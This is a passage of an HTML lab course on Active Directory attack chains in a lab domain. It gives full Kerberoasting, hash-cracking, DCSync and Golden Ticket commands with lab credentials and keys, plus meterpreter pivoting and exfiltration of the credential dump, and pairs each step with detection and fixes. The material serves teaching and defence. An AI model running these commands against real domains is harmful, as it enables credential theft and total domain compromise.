+    <pre><code>Group name     Domain Admins
+Comment        Designated administrators of the domain
+Members
+
+-------------------------------------------------------------------------------
+Administrator            svc_backup
+The command completed successfully.</code></pre>
+  </div>
+
+  <h4>Explanation</h4>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Command</th><th>Question it answers</th><th>Why a low-priv user can run it</th></tr></thead>
+      <tbody>
+        <tr><td><code>whoami</code></td><td>What identity do I hold here?</td><td>n/a</td></tr>
+        <tr><td><code>nltest /dsgetdc:ws08.local</code></td><td>Where is the DC (= KDC = DNS)?</td><td>Any member must be able to find the DC; that is how Windows logon works</td></tr>
+        <tr><td><code>net group "Domain Admins" /domain</code></td><td>Who rules the domain?</td><td>By default, <em>any authenticated user</em> can read domain group membership</td></tr>
+        <tr><td>SPN sweep (LDAP)</td><td>Which accounts are kerberoastable?</td><td>SPNs must be readable by everyone for Kerberos service lookup to function</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <p><strong>The observation that makes the whole chain work:</strong> <code>svc_backup</code>, a service account with a crackable password <em>and</em> an SPN, is a member of <strong>Domain Admins</strong>. Service accounts get "temporary" admin rights for some migration and never get reduced; this is one of the most common real-world findings there is. A service account is also attractive because its password is on a schedule: set once for a service, never rotated, never typed by a human who might complain about complexity.</p>
+
+  <h4>Fix</h4>
+  <p>No service account should ever hold admin rights (Lesson 16 goes deep). On the detection side: alert when a service account appears in a privileged group, and restrict who may read sensitive directory attributes if your compliance requires it.</p>
+
+  <h4>Journal checkpoint</h4>
+  <p>Paste the Domain Admins listing and the SPN list. Write one sentence: why is a service account in Domain Admins worse than a human admin with the same password?</p>
+
+  <div class="content-card card-green task-below" id="task-4">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>TASK 4: Recon: Find the Planted Mistake</div>
+    <p class="task-file"><strong>Where:</strong> <code>ws08-win11</code> foothold</p>
+    <p><strong>Do:</strong> Run the three commands by hand from the ws08-win11 foothold. Identify the misconfiguration and hypothesize what it will be worth to an attacker.</p>
+    <p><strong>Submit:</strong> Domain Admins listing showing <code>svc_backup</code>, the SPN account list, and your one-paragraph "what this is worth" analysis.</p>
+  </div>
+</section>
+
+<section id="lesson-6" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-6),#ef4444)">6</div>
+    <div><h2>Kerberoasting</h2><div class="lesson-meta">TGS-REP capture, Rubeus, impacket GetUserSPNs, hash anatomy</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>Why any user can demand a service ticket for any SPN</li>
+      <li>Capturing the crackable TGS-REP hashes: Rubeus (foothold) and impacket (Kali) paths</li>
+      <li>Reading a <code>$krb5tgs$23$</code> hash line field by field</li>
+    </ul>
+  </div>
+  <p>You now know which accounts are roastable. Kerberoasting (T1558.003) is the act of requesting service tickets <em>purely to capture the encrypted reply</em> and brute-force it offline. The tells: one account requesting service tickets for many SPNs it never uses, and etype 23 in the request.</p>
+
+  <h4>Probe</h4>
+  <p>From the foothold, ask the KDC for a service ticket the way any application would. Rubeus is pre-staged at <code>C:\Tools\rubeus.exe</code>:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>C:\Tools\rubeus.exe kerberoast /domain:ws08.local /dc:192.168.77.53 /creduser:ws08.local\student01 /credpassword:ChamplainWaze! /nowrap</code></pre>
+  </div>
+  <p>Or from Kali with impacket; first list, then request:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code>impacket-GetUserSPNs ws08.local/student01:ChamplainWaze! -dc-ip 192.168.77.53
+impacket-GetUserSPNs ws08.local/student01:ChamplainWaze! -dc-ip 192.168.77.53 -request | tee /tmp/tgs.txt</code></pre>
+  </div>
+  <div class="info-box warning">
+    <div class="info-box-label">Lab quirk: KDC_ERR_ETYPE_NOSUPP</div>
+    <p>This 2025 KDC rejects impacket's TGS-REP capture with <code>KDC_ERR_ETYPE_NOSUPP</code>: the listing works, but <code>-request</code> yields zero hashes on this build. If you see it, do not burn class time: the Rubeus path above is the verified roast and matches the RAT narrative anyway. This is realistic: tools break against real KDCs and you switch tools, not principles.</p>
+    <p>If impacket instead fails with <code>KRB_AP_ERR_SKEW (Clock skew too great)</code>, that is the lab's clock skew, not this quirk — run the command under <code>faketime</code> (see the LAB-ONLY WORKAROUND box in <a href="#lesson-9">Lesson 9</a>).</p>
+  </div>
+
+  <h4>Exploit</h4>
+  <p>Goal: capture one hash per SPN account. The essential lines of the Rubeus output:</p>
+  <div class="content-card">
+    <div class="card-title">Expected output:</div>
+    <pre><code>[*] Total kerberoastable users : 3
+[*] SamAccountName         : svc_sql
+[*] Supported ETypes       : RC4_HMAC
+[*] Hash                   : $krb5tgs$23$*svc_sql$ws08.local$MSSQLSvc/ws08-sql.ws08.local:1433@ws08.local*$C8DD...
+... svc_iis ... svc_backup ...</code></pre>
+  </div>
+
+  <h4>Explanation</h4>
+  <p>Step 2 of the Kerberos dance (Lesson 2) is the whole attack. The KDC answers a TGS request by encrypting the service ticket with the <strong>service account's long-term key</strong>, the key derived from that account's password. It does not and cannot check whether the requester is "allowed" to use the service; that decision belongs to the service itself, later. So any authenticated user can collect ciphertexts that are only as strong as the service account's password.</p>
+  <p>Now read a hash line like an analyst:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">text</span></div>
+    <pre><code>$krb5tgs$23$*svc_sql$ws08.local$MSSQLSvc/ws08-sql.ws08.local:1433@ws08.local*$C8DD...$&lt;checksum&gt;
+ |       |   |        |          |                                     |      |
+ |       |   |        |          SPN the ticket was for                |      integrity
+ |       |   |        realm                                encrypted blob (RC4,
+ |       |   account name                                   key = MD4 of the
+ |       etype 23 = RC4-HMAC-MD5                            account password)
+ john/hashcat token format</code></pre>
+  </div>
+  <p>Cracking (next lesson) is simply: guess a password → derive its RC4 key → see if it decrypts the blob and validates the checksum. Offline, at your own speed, with zero further contact with the domain. From the network's point of view the attack is already over; it consisted of a handful of perfectly ordinary ticket requests.</p>
+
+  <h4>Fix</h4>
+  <p>gMSA (group Managed Service Accounts) with 120-bit auto-rotated passwords makes roasting useless; AES-only enforcement makes it slow; and privileged accounts must never have SPNs at all. See Lesson 16.</p>
+
+  <h4>Journal checkpoint</h4>
+  <p>Annotate one captured hash field-by-field in your journal. Then answer: whose password is being brute-forced: the requester's, or the service's? Why is that distinction the entire attack?</p>
+
+  <div class="content-card card-green task-below" id="task-5">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg><span style="display:inline-block;margin-left:8px;padding:1px 8px;background:var(--color-accent-green-strong);color:#052e16;font-size:0.7rem;font-weight:700;letter-spacing:0.06em;border-radius:4px;vertical-align:middle;">REQUIRED</span>TASK 5: Kerberoasting: Capture the Hashes</div>
+    <p class="task-file"><strong>Where:</strong> <code>ws08-win11</code> or <code>Kali</code></p>
+    <p><strong>Do:</strong> Roast all three SPN accounts with Rubeus or impacket. Save the hashes to a file. If you used impacket and hit <code>KDC_ERR_ETYPE_NOSUPP</code>, document it and switch to Rubeus.</p>
+    <p><strong>Submit:</strong> The three <code>$krb5tgs$23$</code> hashes with account names and SPNs annotated.</p>
+  </div>
+</section>
+
+<section id="lesson-7" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-7),#22d3ee)">7</div>
+    <div><h2>Cracking the Hashes</h2><div class="lesson-meta">john, hashcat, pass.txt wordlist, offline cracking, why it is quiet</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>What offline cracking actually computes</li>
+      <li>Running john and hashcat against TGS-REP hashes, and reading their output</li>
+      <li>Why this phase produces no alerts whatsoever</li>
+    </ul>
+  </div>
+
+  <h4>Probe / Exploit</h4>
+  <p>Goal: turn the captured ciphertexts into plaintext passwords. By hand on Kali (hashes in <code>/tmp/tgs.txt</code>, wordlist <code>/tmp/pass.txt</code>):</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code># john — human-readable progress
+john --wordlist=/tmp/pass.txt --format=krb5tgs /tmp/tgs.txt
+john --show --format=krb5tgs /tmp/tgs.txt
+
+# hashcat — same attack, GPU-class speed (CPU mode 13100 works here; AES hashes use 19700)
+hashcat -m 13100 -a 0 /tmp/tgs.txt /tmp/pass.txt -D 1
+hashcat -m 13100 /tmp/tgs.txt --show</code></pre>
+  </div>
+  <p>Verified result:</p>
+  <div class="content-card">
+    <div class="card-title">Expected output:</div>
+    <pre><code>?:trustno1!
+2 password hashes cracked, 0 left</code></pre>
+  </div>
+  <p><code>svc_backup:trustno1!</code>, the service account that recon (Lesson 5) showed to be a <strong>Domain Admin</strong>. A service password is now a Domain Admin credential.</p>
+
+  <h4>Explanation</h4>
+  <p>Each guess is hashed through the RC4 key derivation (for etype 23, the key <em>is</em> MD4 of the password) and tried against the ticket blob's checksum. Nothing is sent to the domain: no failed logons (4625), no lockouts, no KDC involvement. This is why kerberoasting is prized: detection opportunities are confined to the <em>request</em> in Lesson 6; the cracking itself happens in an armchair. Two professional habits worth building now: dedupe hashes by account before cracking, and record which crack produced which credential; your report will need it.</p>
+  <p>Tool choice is taste (see the variations below); the mechanics are identical.</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Tool / format</th><th>When to reach for it</th></tr></thead>
+      <tbody>
+        <tr><td><code>john --format=krb5tgs</code></td><td>Classroom-scale cracking; readable progress states (<code>Loaded</code>/<code>Remaining</code>); <code>0 left</code> is a satisfying completeness check</td></tr>
+        <tr><td><code>hashcat -m 13100</code> (RC4)</td><td>Speed; scales to GPU. <code>-D 1</code> forces CPU in a lab VM without a GPU</td></tr>
+        <tr><td><code>hashcat -m 19700</code> (AES256)</td><td>For <code>$krb5tgs$18$</code> hashes, the realistic 2025 case. Slow by design</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>Fix</h4>
+  <p>Long, random, rotated service passwords (gMSA) are the only real defense against offline cracking; complexity rules on human-chosen passwords lose to a good wordlist and GPUs alike. Kill RC4 (Lesson 16) to force attackers into the slow lane.</p>
+
+  <h4>Journal checkpoint</h4>
+  <p>Record: which account, which password, how long the crack took, and how many hashes were still uncracked. Then answer: why did this phase generate no security events on the domain?</p>
+
+  <div class="content-card card-green task-below" id="task-6">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg><span style="display:inline-block;margin-left:8px;padding:1px 8px;background:var(--color-accent-green-strong);color:#052e16;font-size:0.7rem;font-weight:700;letter-spacing:0.06em;border-radius:4px;vertical-align:middle;">REQUIRED</span>TASK 6: Crack the Hashes</div>
+    <p class="task-file"><strong>Where:</strong> <code>Kali</code></p>
+    <p><strong>Do:</strong> Crack all captured hashes with john or hashcat (wordlist <code>/tmp/pass.txt</code>). Map each cracked password to its account and SPN.</p>
+    <p><strong>Submit:</strong> Cracking output showing <code>0 left</code>, plus your account→password map.</p>
+  </div>
+</section>
+
+
+        <!-- ==== FRAGMENT 3 (lessons 8-11: DCSync & forged tickets) ==== -->
+<section id="lesson-8" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-1),var(--color-accent-blue-strong))">8</div>
+    <div><h2>DCSync: The Keys to the Kingdom</h2><div class="lesson-meta">T1003.006, secretsdump, DRSUAPI replication, dump anatomy</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>Why a Domain Admin password equals every credential in the domain</li>
+      <li>What DCSync is at the protocol level, and why it looks like normal traffic</li>
+      <li>Reading a secretsdump: which line unlocks which later attack</li>
+    </ul>
+  </div>
+  <p>You hold <code>svc_backup:trustno1!</code>, and recon showed it is a Domain Admin. This lesson converts that password into <em>every key in the domain</em> without running a single command on the Domain Controller. The tells: replication traffic (DRSUAPI) from a host that is not a domain controller.</p>
+
+  <h4>Probe</h4>
+  <p>Before dumping anything, confirm what you have and why it works. Ask yourself: what makes a Domain Admin special? Not the title, the <em>rights</em>. Among them: <code>DS-Replication-Get-Changes-All</code>, the right to request any account's secrets during directory replication. That right exists so domain controllers can keep each other in sync.</p>
+
+  <h4>Exploit: pivot through ws08-win11, exfiltrate over the C2 channel</h4>
+  <p><strong>What a pivot is.</strong> The attacker's Kali box has no direct route into the internal target — and, more to the point of this exercise, the attacker wants to work from the compromised Win11 host's <em>position in the network</em>. So we "pivot" through ws08-win11: the traffic that reaches the DC is <em>sourced from the pivot</em>, exactly like a real intruder's foothold. The attacker is never on the DC; they are standing on ws08-win11 and making the DC hand over its keys. This whole step <em>is</em> the lateral-movement simulation.</p>
+
+  <h4>The pivot mechanics</h4>
+  <p>You already have a meterpreter session on ws08-win11 (Lesson 4). Use it to position yourself inside the target network and, optionally, to open a path back to Kali. First, register a route to the internal subnet through the session and confirm it:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — meterpreter]</span></div>
+    <pre><code>run autoroute -s 192.168.77.0/24
+run autoroute -p</code></pre>
+  </div>
+  <p>This is the "I am now positioned inside the network" step: even if the packets technically travel the same physical mesh, the exercise is that the <em>pivot host</em> is the source of the traffic to the DC. Optionally, expose the DC's ports back to Kali so a tool on Kali can reach them through the session:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — meterpreter]</span></div>
+    <pre><code>portfwd add -l 1445 -r 192.168.77.53 -p 445
+portfwd add -l 1389 -r 192.168.77.53 -p 389</code></pre>
+  </div>
+
+  <h4>Run the DCSync from the pivot</h4>
+  <p>Now the dump itself. <strong>Primary path:</strong> the tool runs <em>on ws08-win11</em> (an impacket copy installed on the pivot), so its packets to the DC are sourced from the pivot's IP. <code>impacket-secretsdump</code> performs the DCSync (MS-DRSR replication); the <code>svc_backup</code> credential is what makes the replication request legitimate. Run it from the pivot and write the dump there:</p>
+  <div class="info-box tip">
+    <div class="info-box-label">impacket note</div>
+    <p><code>impacket-secretsdump</code> is what performs the DCSync here, and on the <strong>primary path it runs on the pivot itself</strong> — the same way a real intruder works from their foothold. <strong>Alternate path:</strong> keep the tool on Kali but push the traffic through the pivot — point <code>impacket-secretsdump</code> at the forwarded ports (<code>127.0.0.1</code> via the <code>portfwd</code> above) or chain it through a meterpreter SOCKS proxy with <code>proxychains</code>. Either way the traffic still <em>enters the network from the pivot</em>, which is the point. If secretsdump fails with <code>KRB_AP_ERR_SKEW (Clock skew too great)</code>, run it under <code>faketime</code> (see the LAB-ONLY WORKAROUND box in <a href="#lesson-9">Lesson 9</a>).</p>
+  </div>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>impacket-secretsdump 'ws08.local/svc_backup:trustno1!@192.168.77.53' &gt; C:\Users\Public\dump.txt</code></pre>
+  </div>
+
+  <h4>Exfiltrate the dump over the C2 channel</h4>
+  <p>Keep the krbtgt key for later (Lesson 9) and pull the dump home to Kali. The channel is the meterpreter session you are already sitting in <em>on the pivot host</em> — nothing new needs to be opened:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — meterpreter]</span></div>
+    <pre><code>download C:\Users\Public\dump.txt /tmp/dump.txt</code></pre>
+  </div>
+  <p>On Kali, isolate the keys you will need. Expected output:</p>
+  <div class="content-card">
+    <div class="card-title">Expected output:</div>
+    <pre><code>krbtgt:502:aad3b435b51404eeaad3b435b51404ee:194b9b8917e7cbf0cd8dbbaeafd99d5c:::
+krbtgt:aes256-cts-hmac-sha1-96:e6c098c63b3bdda30bfc64da76890b37dd10608adc2fb556feb534b921ca2e30
+WS08-DC$:1000:...:&lt;machine NTLM&gt;...</code></pre>
+  </div>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code>grep -E '^krbtgt|^WS08-DC\$|^svc_backup' /tmp/dump.txt</code></pre>
+  </div>
+
+  <h4>Explanation</h4>
+  <p>secretsdump performs a <em>legitimate-looking replication request</em> over the network: the same MS-DRSR protocol exchange two DCs use to sync. No code runs on the DC. No agent, no files touched, no service installed. To a casual observer the traffic is the directory doing its job; the anomaly is purely that the <em>requester is not a domain controller</em>.</p>
+  <p>Now read the dump like an operator: each line is a key to a different door (secretsdump line anatomy: <code>name:RID:LMhash:NThash:::</code>, where the LM half is the empty placeholder <code>aad3b435…</code>):</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Dump line</th><th>What it is</th><th>What it unlocks</th></tr></thead>
+      <tbody>
+        <tr><td><code>krbtgt:502:…:194b9b89…</code> + the <code>aes256</code> key</td><td>The KDC's own signing key (RC4 and AES forms)</td><td><strong>Golden Ticket</strong>: forge any TGT, any identity (Lesson 9)</td></tr>
+        <tr><td><code>WS08-DC$:1000:…</code></td><td>The DC's machine account hash</td><td><strong>Silver Ticket</strong>: forge service tickets for the DC (Lesson 10)</td></tr>
+        <tr><td><code>svc_backup</code> / <code>Administrator</code> lines</td><td>Live account NT hashes</td><td><strong>Pass-the-Hash</strong>: direct remote access (Lesson 13)</td></tr>
+        <tr><td>everything else</td><td>Every user and machine in the domain</td><td>Offline cracking, password-reuse attacks, the full incident report</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <div class="info-box tip">
+    <div class="info-box-label">RID 502 and RID 500</div>
+    <p>RIDs are the last part of a SID: the unique number of an account inside the domain. <code>500</code> is the built-in <code>Administrator</code>; <code>502</code> is always <code>krbtgt</code>. You will hard-code RID 500 into your forged PAC in Lesson 9 to impersonate Administrator.</p>
+  </div>
+
+  <div class="info-box warning">
+    <div class="info-box-label">Lab quirk: DCSync needs a Domain Admin, not workstation SYSTEM</div>
+    <p>Run DCSync as <code>svc_backup</code> (the planted Domain Admin), not as the Win11 foothold's <code>NT AUTHORITY\SYSTEM</code>. The workstation machine account <code>WS-08-WIN11$</code> has no replication rights: <code>secretsdump</code>/<code>lsadump::dcsync</code> from SYSTEM fails with <code>GetNCChanges: 0x000020f7</code> (or mimikatz "only works if this computer account has replication privileges"). This is the teaching point: recon finds <code>svc_backup</code> in Domain Admins, and that credential is what turns the foothold into total domain compromise.</p>
+  </div>
+
+  <h4>Fix</h4>
+  <p>Monitor Event <strong>4662</strong> for replication-rights usage with the replication GUIDs from a non-DC host; tier your admins so only DC-sync rights holders are DCs' peers; and treat any Domain Admin credential as already-compromised material: rotate, and rotate <code>krbtgt</code> twice when in doubt (Lesson 14).</p>
+
+  <h4>Journal checkpoint</h4>
+  <p>Paste the <code>krbtgt</code> and <code>WS08-DC$</code> lines and annotate each with which later attack it enables. Answer: why did this attack leave no trace <em>on</em> the Domain Controller itself?</p>
+
+  <div class="content-card card-green task-below" id="task-7">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>TASK 7: DCSync: Extract the Domain Keys</div>
+    <p class="task-file"><strong>Where:</strong> <code>Kali</code></p>
+    <p><strong>Do:</strong> Run secretsdump from the ws08-win11 pivot as shown above, pull the dump back to Kali over the meterpreter channel, and isolate the <code>krbtgt</code>, <code>WS08-DC$</code> and <code>svc_backup</code> lines. Note the RIDs.</p>
+    <p><strong>Submit:</strong> The annotated key lines plus one paragraph on why DCSync traffic is hard to spot.</p>
+  </div>
+</section>
+
+<section id="lesson-9" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-2),var(--color-accent-green-strong))">9</div>
+    <div><h2>Golden Ticket ★</h2><div class="lesson-meta">T1558.001, forged TGT, PAC forgery, ticketer, describeTicket, the persistence artifact</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>What a Golden Ticket really is: a forged TGT with a self-written PAC</li>
+      <li>Forging one in RC4 (classic) and AES256 (modern) with impacket</li>
+      <li>Using it with zero credentials, and why password resets cannot stop it</li>
+      <li>Reading the forged ticket's tells: 10-year lifetime, impossible identity</li>
+    </ul>
+  </div>
+  <p>This is the persistence artifact of the course. A Golden Ticket is a <strong>forged TGT, signed with the <code>krbtgt</code> key</strong>. The KDC accepts it because the signature is valid, and a valid signature means the holder of the signing key is the authority. Any user, any groups, any lifetime. The tells for defenders: tickets whose lifetimes are absurd (10 years), and users whose PAC claims do not match reality.</p>
+
+  <h4>Probe</h4>
+  <p>You already have the material from Lesson 8: the <code>krbtgt</code> NTLM hash <code>194b9b8917e7cbf0cd8dbbaeafd99d5c</code> and its AES256 key. One ingredient remains: the domain SID (<code>S-1-5-21-308431957-3598334045-657958698</code>), which any low-priv user can read from LDAP:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code>impacket-lookupsid 'ws08.local/student01:ChamplainWaze!@192.168.77.53' | grep -oE 'S-1-5-21-[0-9-]+'</code></pre>
+  </div>
+
+  <h4>Exploit</h4>
+  <p>Goal: mint a TGT claiming to be <code>Administrator</code> (RID 500) in <code>Domain Admins</code> (group 512), valid for ten years. The AES256 forge is the one that works against this KDC; the RC4 variant is shown for completeness but is rejected here (see the quirk box below):</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code>cd /tmp
+DOMAIN_SID=S-1-5-21-308431957-3598334045-657958698
+
+# AES256 golden ticket — the working path for this KDC
+faketime '2026-11-19 02:42:00' impacket-ticketer \
+    -aesKey e6c098c63b3bdda30bfc64da76890b37dd10608adc2fb556feb534b921ca2e30 \
+    -domain-sid $DOMAIN_SID -domain ws08.local -user-id 500 -groups 512 Administrator
+
+faketime '2026-11-19 02:42:00' impacket-describeTicket Administrator.ccache
+
+# classic RC4 golden ticket (the mimikatz-equivalent) — REJECTED by this KDC,
+# shown only so you recognize it in tooling and reports:
+# impacket-ticketer -nthash 194b9b8917e7cbf0cd8dbbaeafd99d5c -domain-sid $DOMAIN_SID \
+#     -domain ws08.local -user-id 500 -groups 512 Administrator</code></pre>
+  </div>
+  <p>Read what you just made: every parameter above is a claim you wrote into the PAC:</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Parameter</th><th>The claim it writes</th></tr></thead>
+      <tbody>
+        <tr><td><code>-user-id 500</code></td><td>"I am RID 500", the built-in Administrator account</td></tr>
+        <tr><td><code>-groups 512</code></td><td>"I am in group 512", Domain Admins. The PAC group list is self-asserted once you can sign</td></tr>
+        <tr><td><code>-nthash / -aesKey</code></td><td>The <code>krbtgt</code> key that signs the whole thing, the only reason the KDC will believe it</td></tr>
+        <tr><td>default lifetime</td><td>10 years (vs ~10 hours for a real TGT). Convenient for attackers, glaring for defenders</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <div class="info-box warning">
+    <div class="info-box-label">Lab quirk: this KDC rejects RC4 Golden Tickets</div>
+    <p>Forging with <code>-nthash</code> (RC4) is rejected by this KDC with <code>KDC_ERR_ETYPE_NOSUPP</code> when used; only the AES256 forge (<code>-aesKey &lt;krbtgt aes256&gt;</code>) works and lists the DC C$. The RC4 <code>-nthash</code> variant is shown above for completeness but does <strong>NOT</strong> work against this lab KDC.</p>
+  </div>
+
+  <div class="info-box warning">
+    <div class="info-box-label">LAB-ONLY WORKAROUND — never do this in production</div>
+    <p><strong>Clock skew:</strong> the <code>ws08-dc</code> VM clock runs at UTC+8, so it disagrees with your Kali clock by hours. Kerberos tolerates only about ±5 minutes, so every Kerberos-touching command fails with <code>KRB_AP_ERR_SKEW (Clock skew too great)</code> unless you match the KDC's time:</p>
+    <ul>
+      <li><strong>Check the DC's time first</strong> — from Windows, read what the KDC thinks the time is: <code>net time \\ws08-dc</code>.</li>
+      <li><strong>Match it</strong> — run every Kerberos-touching command (impacket <code>GetUserSPNs</code>/<code>secretsdump</code>/<code>ticketer</code>/<code>smbclient -k</code>, etc.) under <code>faketime '&lt;DC time&gt;'</code> so the client clock agrees with the KDC within the ~5 min tolerance. Example: <code>faketime '2026-11-19 02:42:00' impacket-ticketer …</code>.</li>
+    </ul>
+    <p>This exists <em>only</em> because of the lab's VM clock skew. In real engagements you fix the clock — you never fake it. (Metasploit psexec/meterpreter do not need this: NTLM-based, not Kerberos.)</p>
+  </div>
+
+  <p><code>describeTicket</code> confirms the forgery: user <code>Administrator</code> (RID 500), group 512 (Domain Admins), 10-year <code>Endtime</code>.</p>
+
+  <h4>Use it: no password anywhere in the chain</h4>
+  <p>A ticket is only theory until it opens something. Point every Kerberos-aware tool at the ccache (<code>-k</code> = use the ticket cache, <code>-no-pass</code> = do not prompt):</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code>export KRB5CCNAME=/tmp/Administrator.ccache
+printf 'use c$\nls\nexit\n' | impacket-smbclient -k -no-pass ws08-dc.ws08.local -target-ip 192.168.77.53</code></pre>
+  </div>
+  <div class="content-card">
+    <div class="card-title">Expected output:</div>
+    <pre><code>drw-rw-rw-          0  Mon Nov 16 22:06:01 2026 EasyTier
+drw-rw-rw-          0  Tue Nov 17 06:02:15 2026 inetpub
+drw-rw-rw-          0  Mon Nov 16 23:57:51 2026 ProgramData
+drw-rw-rw-          0  Mon Nov 16 23:58:17 2026 Windows</code></pre>
+  </div>
+
+  <h4>Explanation</h4>
+  <p>Why does the domain believe this? Authentication is <em>signature verification</em>. The KDC checks: is this TGT signed by the current <code>krbtgt</code> key? Yes → the PAC inside is truth, no matter what it claims. You never proved a password; you proved possession of the signing key, which is what the whole domain trusts.</p>
+  <p>Two consequences follow from this:</p>
+  <ul>
+    <li><strong>Password resets do not kill Golden Tickets.</strong> The PAC is signed by the <code>krbtgt</code> key, not by anything tied to <code>svc_backup</code>'s or <code>Administrator</code>'s current password. Demonstrated live: after resetting <code>svc_backup</code>, the forged ticket still listed the DC's C$.</li>
+    <li><strong>Only the krbtgt rotation kills them</strong>, and since the previous key is kept valid for replication grace, it takes a <em>double</em> reset to fully evict a forged ticket (Lesson 14 makes this the final exercise).</li>
+  </ul>
+  <div class="info-box tip">
+    <div class="info-box-label">What the KDC still sees</div>
+    <p>Using a Golden Ticket does generate TGS requests (Event 4769), but for a user who never obtained a real TGT (no preceding 4768), with an impossible ticket lifetime. That gap is the detection story of Lesson 15.</p>
+  </div>
+
+  <h4>Fix</h4>
+  <p>Rotate <code>krbtgt</code> twice after any suspected compromise; monitor for impossible lifetimes and PAC anomalies; use Protected Users / tiering so the blast radius of one stolen key is bounded. Lesson 16 collects the full remediation list.</p>
+
+  <h4>Journal checkpoint</h4>
+  <p>Paste your <code>describeTicket</code> summary and annotate each forged claim. Answer in one paragraph: why is <code>krbtgt</code> compromise considered "assume total domain compromise", and what, operationally, is the only cure?</p>
+
+  <div class="content-card card-green task-below" id="task-8">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg><span style="display:inline-block;margin-left:8px;padding:1px 8px;background:var(--color-accent-green-strong);color:#052e16;font-size:0.7rem;font-weight:700;letter-spacing:0.06em;border-radius:4px;vertical-align:middle;">REQUIRED</span>TASK 8: Golden Ticket: Forge &amp; Use</div>
+    <p class="task-file"><strong>Where:</strong> <code>Kali</code></p>
+    <p><strong>Do:</strong> Forge the AES256 ticket (the RC4 variant is rejected by this KDC — note that), inspect it with <code>describeTicket</code>, then use it to list the DC's C$ with <code>smbclient -k -no-pass</code>. Run the commands above.</p>
+    <p><strong>Submit:</strong> The <code>describeTicket</code> summary with claims annotated + the C$ listing taken with no credentials.</p>
+  </div>
+</section>
+
+<section id="lesson-10" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-3),var(--color-accent-purple-strong))">10</div>
+    <div><h2>Silver Ticket</h2><div class="lesson-meta">T1558.002, forged TGS, machine account hash, fully offline, scope vs golden</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>Forging a service ticket (TGS) with the DC machine account's key</li>
+      <li>Why the Silver Ticket is the stealthiest artifact in the module: no KDC contact, ever</li>
+      <li>Golden vs Silver: power, scope, and how each one dies</li>
+    </ul>
+  </div>
+  <p>The little sibling of the Golden Ticket, and the one blue teams fear more. A Silver Ticket is a forged <strong>service ticket</strong> (TGS), signed with the <em>service account's</em> key instead of <code>krbtgt</code>. Here the service is <code>cifs/ws08-dc.ws08.local</code> (SMB file service on the DC), which runs as the DC's machine account, whose hash you have from the Lesson 8 dump. The tell: service access with <em>no corresponding Kerberos events at all</em>.</p>
+
+  <h4>Probe</h4>
